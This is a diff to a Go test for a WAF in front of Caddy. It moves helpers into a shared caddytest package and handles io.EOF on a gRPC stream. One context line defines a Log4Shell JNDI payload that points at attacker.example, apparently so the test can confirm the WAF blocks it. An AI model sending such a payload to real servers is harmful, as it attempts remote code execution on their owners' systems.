@@ -9,6 +9,8 @@ package app
 import (
 	"context"
 	"crypto/tls"
+	"errors"
+	"io"
 	"net"
 	"net/http"
 	"strconv"
@@ -25,6 +27,8 @@ import (
 	"google.golang.org/grpc/reflection"
 	reflectionpb "google.golang.org/grpc/reflection/grpc_reflection_v1"
 	"google.golang.org/grpc/status"
+
+	"github.com/footprintai/containarium/internal/caddytest"
 )
 
 const jndi = "${jndi:ldap://attacker.example/a}"
@@ -57,7 +61,7 @@ func (r wireRequest) chunks(host string) []string {
 
 // armedTraffic asserts what an armed WAF must let through and must still block,
 // then records what it does to other ordinary requests.
-func armedTraffic(t *testing.T, c *realCaddy, hits *atomic.Int64) {
+func armedTraffic(t *testing.T, c *caddytest.Caddy, hits *atomic.Int64) {
 	t.Helper()
 	const jsonBody = `{"name":"widget","quantity":3}`
 	// One length-prefixed, uncompressed gRPC message.
@@ -70,7 +74,7 @@ func armedTraffic(t *testing.T, c *realCaddy, hits *atomic.Int64) {
 		"JSON DELETE": {method: "DELETE", contentType: "application/json", body: jsonBody},
 	}
 	for name, r := range allowed {
-		expect(t, c, hits, "armed, "+name, r.chunks(wafWebHost), http.StatusOK, true)
+		c.Expect(t, hits, "armed, "+name, wafWebHost, r.chunks(wafWebHost), http.StatusOK, true)
 	}
 
 	// Only the method list is widened: the rules still apply. gRPC content types
@@ -86,7 +90,7 @@ func armedTraffic(t *testing.T, c *realCaddy, hits *atomic.Int64) {
 		"unlisted type (rule 920420)":   {method: "POST", contentType: "application/x-unlisted", body: "x"},
 	}
 	for name, r := range blocked {
-		expect(t, c, hits, "armed, "+name, r.chunks(wafWebHost), http.StatusForbidden, false)
+		c.Expect(t, hits, "armed, "+name, wafWebHost, r.chunks(wafWebHost), http.StatusForbidden, false)
 	}
 
 	// Recorded, not asserted: other ordinary requests, and what is not seen.
@@ -116,7 +120,7 @@ func armedTraffic(t *testing.T, c *realCaddy, hits *atomic.Int64) {
 			"Connection: Upgrade", "Upgrade: websocket", "Sec-WebSocket-Version: 13", "Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ=="}}},
 	} {
 		before := hits.Load()
-		got := c.send(t, wafWebHost, r.chunks(wafWebHost))
+		got := c.Send(t, wafWebHost, r.chunks(wafWebHost))
 		t.Logf("recorded, %s: status %d, reached backend %v", r.name, got, hits.Load() > before)
 	}
 }
@@ -144,9 +148,9 @@ type grpcResult struct {
 }
 
 // realGRPC makes a unary call, a server stream and a bidirectional stream.
-func realGRPC(t *testing.T, c *realCaddy, step string) grpcResult {
+func realGRPC(t *testing.T, c *caddytest.Caddy, step string) grpcResult {
 	t.Helper()
-	conn, err := grpc.NewClient("passthrough:///"+c.tlsAddr,
+	conn, err := grpc.NewClient("passthrough:///"+c.TLSAddr,
 		// The certificate comes from this process's own throwaway CA.
 		grpc.WithTransportCredentials(credentials.NewTLS(&tls.Config{ServerName: wafRPCHost, InsecureSkipVerify: true})), //nolint:gosec
 		grpc.WithAuthority(wafRPCHost))
@@ -176,12 +180,15 @@ func realGRPC(t *testing.T, c *realCaddy, step string) grpcResult {
 	// A bidirectional stream waits for a reply while the request is still open.
 	stream, err := reflectionpb.NewServerReflectionClient(conn).ServerReflectionInfo(within(8 * time.Second))
 	if err == nil {
+		// Send returns a bare io.EOF when the stream has already been ended,
+		// as a refused route can do before the request goes out. The status
+		// is then Recv's to report.
 		err = stream.Send(&reflectionpb.ServerReflectionRequest{
 			MessageRequest: &reflectionpb.ServerReflectionRequest_ListServices{},
 		})
-	}
-	if err == nil {
-		_, err = stream.Recv()
+		if err == nil || errors.Is(err, io.EOF) {
+			_, err = stream.Recv()
+		}
 	}
 	out.bidi = status.Code(err)
 
